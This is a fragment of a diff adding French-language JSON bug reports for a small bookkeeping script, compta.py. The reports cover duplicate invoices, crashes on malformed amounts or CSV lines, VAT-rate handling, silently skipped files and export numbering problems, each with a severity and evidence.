+      "gravite": "moyen",
+      "preuve": "Pièce avec « TVA 5,5 % » : ValueError « champ introuvable ». Loyer enregistré en cp1252 (encodage Windows, pourtant accepté pour le relevé) : UnicodeDecodeError. Aucun résultat pour le mois, message incompréhensible pour l'utilisateur."
+     },
+     {
+      "titre": "Relevé incohérent : plantage, le message explicatif est perdu et les sorties restent à moitié écrites",
+      "gravite": "moyen",
+      "preuve": "Ligne des frais de 7,90 retirée du relevé : AssertionError « La banque comptable ne retombe pas sur le relevé ». L'alerte « Bloquant… Redemander le relevé » n'est jamais affichée. ouvert.json est déjà réécrit, les autres fichiers ne le sont pas (anciens s'ils existaient)."
+     },
+     {
+      "titre": "Un dossier de pièces introuvable ne provoque aucune erreur",
+      "gravite": "moyen",
+      "preuve": "« compta.py 2026-11 --pieces nexiste » se termine normalement et réécrit sorties/2026-11 sans aucune vente ni achat, toutes les opérations en « sans pièce ». Une faute de frappe écrase les bons fichiers."
+     },
+     {
+      "titre": "L'export comptable n'a aucun code de compte auxiliaire",
+      "gravite": "moyen",
+      "preuve": "Dans export-comptable-2026-11.txt, CompAuxNum est vide sur toutes les lignes alors que CompAuxLib est rempli ; les codes « aux » de regles.json (CYCLO, GOMME…) ne sont jamais utilisés et les clients n'en ont pas. Le comptable doit affecter les tiers à la main."
+     },
+     {
+      "titre": "Numérotation des écritures non chronologique dans l'export",
+      "gravite": "mineur",
+      "preuve": "L'écriture 8 est datée du 28/11, la 9 du 01/11, puis la banque repart au 03/11 : les numéros suivent le type de journal et non la date."
+     }
+    ]
+   },
+   {
+    "grave": 4,
+    "moyen": 6,
+    "mineur": 2,
+    "defauts": [
+     {
+      "titre": "Une facture de vente en double est comptée deux fois, sans alerte de doublon",
+      "gravite": "grave",
+      "preuve": "Copie de FV-2026-113.txt en « FV-2026-113 (2).txt » : le programme aboutit, 30 écritures au lieu de 29, TVA sur les débits collectée 372,41 € au lieu de 281,21 € (-13,09 devient 78,11 à payer). Seul indice : la ligne « non réglée » apparaît deux fois. Le dédoublonnage n'existe que dans lire_achats (compta.py, lire_ventes n'en a pas)."
+     },
+     {
+      "titre": "Une facture de vente mal formée fait planter tout le programme au lieu d'être signalée",
+      "gravite": "grave",
+      "preuve": "Total TTC de FV-2026-113 passé à 574,20 : « AssertionError: Écriture déséquilibrée : FV-2026-113 », aucun fichier produit pour le mois. Même plantage avec une quantité « 1,5 x », un avoir aux montants négatifs, ou un montant « 1 200,00 » avec espace insécable. L'alerte « Totaux incohérents » prévue n'est jamais affichée."
+     },
+     {
+      "titre": "Une facture d'avant le premier relevé est écartée définitivement, même quand son paiement arrive",
+      "gravite": "grave",
+      "preuve": "Relevé de décembre avec « CB CYCLOPIECES 88197 » 171,60 € : la ligne reste « sans aucune pièce » au compte 471, alors que la facture est au dossier ; la charge et ses 28,60 € de TVA ne sont jamais comptabilisées. Le même filtre (date < début des relevés) écarte aussi une vente d'octobre encaissée en novembre."
+     },
+     {
+      "titre": "Un taux de TVA autre que 20 % ou un avoir fournisseur bloque tout le mois",
+      "gravite": "grave",
+      "preuve": "« TVA 5,5 % » sur un achat : « Illisible : papeterie-ticket.txt (champ attendu : ^TVA 20 % ...) ». Un avoir fournisseur (« Avoir n° A1 ») : « Illisible : avoir.txt (champ attendu : ^Facture n° ...) ». Aucun classeur ni export n'est produit, et le mode d'emploi n'indique pas comment saisir ces pièces."
+     },
+     {
+      "titre": "Les pièces qui ne finissent pas par « .txt » en minuscules sont ignorées en silence",
+      "gravite": "moyen",
+      "preuve": "outilpro-F7719.txt renommé en .TXT, plus un facture.pdf ajouté : aucun message sur ces fichiers, TVA déductible 244,50 € au lieu de 294,30 €. Seul le débit bancaire ressort « sans aucune pièce » ; une pièce non payée disparaîtrait sans trace."
+     },
+     {
+      "titre": "Un paiement partiel produit deux alertes contradictoires, dont une qui pousse à refacturer",
+      "gravite": "moyen",
+      "preuve": "« VIR MAIRIE FV-2026-113 ACOMPTE » 100 € : une alerte « la banque cite une pièce mais le montant diffère », puis une seconde « Encaissement sans aucune pièce » conseillant, si vente en espèces, de faire une facture et d'ajouter la TVA. La somme reste en 471, la facture reste entièrement impayée, et le rapprochement manuel exige un montant égal."
+     },
+     {
+      "titre": "Au changement d'année, la numérotation des factures déclenche une fausse alerte géante",
+      "gravite": "moyen",
+      "preuve": "Ajout de FV-2027-001 et lancement de 2027-01 : priorité haute « Numéros manquants : [2, 3, 4, ... 110] ». L'année est ignorée dans le contrôle des trous. Cela arrive dès janvier 2027."
+     },
+     {
+      "titre": "Les numéros d'écriture de l'export se répètent d'un mois à l'autre et ne suivent pas les dates",
+      "gravite": "moyen",
+      "preuve": "Le n° 10 désigne l'achat Cyclopièces 88410 dans le FEC de novembre, et la facture FV-2026-118 ajoutée dans celui de décembre. Dans le FEC de novembre, les dates se suivent ainsi : 01/11, 14/11 (avoir), 03/11, ... 28/11, 02/11, ... Le comptable qui importe les mois successifs aura des collisions."
+     },
+     {
+      "titre": "Une ligne vide en « ;;;; » à la fin du relevé bancaire fait planter le programme",
+      "gravite": "moyen",
+      "preuve": "Ajout de « ;;;; » au bout de releve-novembre.csv (fréquent après un passage par un tableur) : « ValueError: invalid literal for int() with base 10: '' », sans indiquer le fichier ni la ligne."
+     },
+     {
+      "titre": "Un montant écrit « 1.200,00 » provoque une erreur Python incompréhensible",
+      "gravite": "moyen",
+      "preuve": "Vente ajoutée avec 1.200,00 / 240,00 / 1.440,00 : « decimal.InvalidOperation: [<class 'decimal.ConversionSyntax'>] », sans nom de fichier ; rien n'est produit."
+     },
+     {
+      "titre": "Un rapprochement manuel dont le libellé contient « : » est ignoré sans message",
+      "gravite": "mineur",
+      "preuve": "Règle « 27/11/2026 VIR REMISE ESPECES REF:12 = FV-2026-117 » dans regles.ini : le programme aboutit sans erreur ni avertissement, l'encaissement reste en attente. configparser coupe la clé au « : » ; plus généralement, une règle qui ne correspond à aucune ligne n'est jamais signalée."
+     },
+     {
+      "titre": "Des titres de colonnes sont tronqués dans les onglets TVA et Impayés",
+      "gravite": "mineur",
+      "preuve": "Conversion du classeur en PDF avec LibreOffice : « Âge en fin de m… » dans Impayés, et les deux intitulés de régime de l'onglet TVA sont coupés (l'en-tête n'a pas de retour à la ligne)."
      }
     ]
    }
